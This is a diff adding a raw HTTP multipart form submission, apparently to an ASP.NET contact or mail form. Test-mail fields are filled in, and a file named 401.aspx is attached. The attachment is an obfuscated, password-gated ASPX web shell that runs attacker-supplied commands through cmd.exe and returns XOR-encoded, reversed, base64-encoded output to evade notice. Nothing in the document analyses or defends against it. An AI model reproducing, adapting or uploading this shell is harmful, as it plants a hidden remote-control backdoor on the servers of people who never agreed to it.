@@ -1,0 +1,38 @@
+------WebKitFormBoundaryVY025qAWMJE30OeQ
+Content-Disposition: form-data; name="__VIEWSTATE"
+
+/wEPDwUKMTM5NTg4Mzg5NWRkUGVKE4Pn/iiwEUDlAQpr5yT8c37Uz3a7qKBIq8Z/tkY=
+------WebKitFormBoundaryVY025qAWMJE30OeQ
+Content-Disposition: form-data; name="__VIEWSTATEGENERATOR"
+
+64BFB98E
+------WebKitFormBoundaryVY025qAWMJE30OeQ
+Content-Disposition: form-data; name="__EVENTVALIDATION"
+
+/wEdAAZn0709k5y3CixleRBTkYh1996N3mwGkWjbg2Ifkp+sUIRwDyqGSag+kl/RfqwWWWTRl0o3P3uj5Gjw7CnplKO3EVY5u54TgWwyd97xcy3QihKekJuqqgYBm/AZmfRxRA7MbKlvuPIkM0T4U5mZyqTM5OYFRDPy+4WVT4O5tt2NSg==
+------WebKitFormBoundaryVY025qAWMJE30OeQ
+Content-Disposition: form-data; name="txtFromName"
+
+Mark
+------WebKitFormBoundaryVY025qAWMJE30OeQ
+Content-Disposition: form-data; name="txtFromEmail"
+
+markw@gmail.com
+------WebKitFormBoundaryVY025qAWMJE30OeQ
+Content-Disposition: form-data; name="txtSubject"
+
+TEST MAIL 2
+------WebKitFormBoundaryVY025qAWMJE30OeQ
+Content-Disposition: form-data; name="txtMessage"
+
+TEST MAIL 2...ignore it too.
+------WebKitFormBoundaryVY025qAWMJE30OeQ
+Content-Disposition: form-data; name="fileAttachment"; filename="401.aspx"
+Content-Type: application/octet-stream
+
+<%@ Page Language="C#" AutoEventWireup="true" %> <%@ Import Namespace="System" %> <%@ Import Namespace="System.Text" %> <%@ Import Namespace="System.Diagnostics" %> <script runat="server"> private string pX1z(string A75, string B8y) { var Qq9 = new StringBuilder(); for (int Ka3 = 0; Ka3 < A75.Length; Ka3++) Qq9.Append((char)(A75[Ka3] ^ B8y[Ka3 % B8y.Length])); return Qq9.ToString(); } protected void Page_Load(object qPz, EventArgs eLo) { string xJ9 = "WTghY1AyenE="; string Vo2 = Request.Form["auth"]; string sp3 = Request.Form["data"]; if (string.IsNullOrEmpty(Vo2) || string.IsNullOrEmpty(sp3)) { Response.Write(Convert.ToBase64String(Encoding.UTF8.GetBytes("Missing params"))); Response.End(); } try { string W2a = Encoding.UTF8.GetString(Convert.FromBase64String(Vo2)); string Iy4 = pX1z(W2a, "zxc!"); string N6x = Encoding.UTF8.GetString(Convert.FromBase64String(xJ9)); if (Iy4 != N6x) { Response.Write(Convert.ToBase64String(Encoding.UTF8.GetBytes("Unauthorized"))); Response.End(); } string rZm = Encoding.UTF8.GetString(Convert.FromBase64String(sp3)); string pYu = pX1z(rZm, "zxc!"); Process cLp = new Process(); cLp.StartInfo.FileName = "cmd.exe"; cLp.StartInfo.Arguments = "/c " + pYu; cLp.StartInfo.RedirectStandardOutput = true; cLp.StartInfo.RedirectStandardError = true; cLp.StartInfo.UseShellExecute = false; cLp.StartInfo.CreateNoWindow = true; cLp.Start(); string U79 = cLp.StandardOutput.ReadToEnd(); string fMq = cLp.StandardError.ReadToEnd(); cLp.WaitForExit(); string oIx = U79 + fMq; string pZk = pX1z(oIx, "5eCuR3"); byte[] rawBytes = Encoding.UTF8.GetBytes(pZk); Array.Reverse(rawBytes); string tYu = Convert.ToBase64String(rawBytes); Response.Write(tYu); } catch (Exception mJo) { string fUw = pX1z(mJo.Message, "5eCuR3"); byte[] errBytes = Encoding.UTF8.GetBytes(fUw); Array.Reverse(errBytes); Response.Write(Convert.ToBase64String(errBytes)); } Response.End(); } </script>
+------WebKitFormBoundaryVY025qAWMJE30OeQ
+Content-Disposition: form-data; name="btnSend"
+
+Send
+------WebKitFormBoundaryVY025qAWMJE30OeQ--
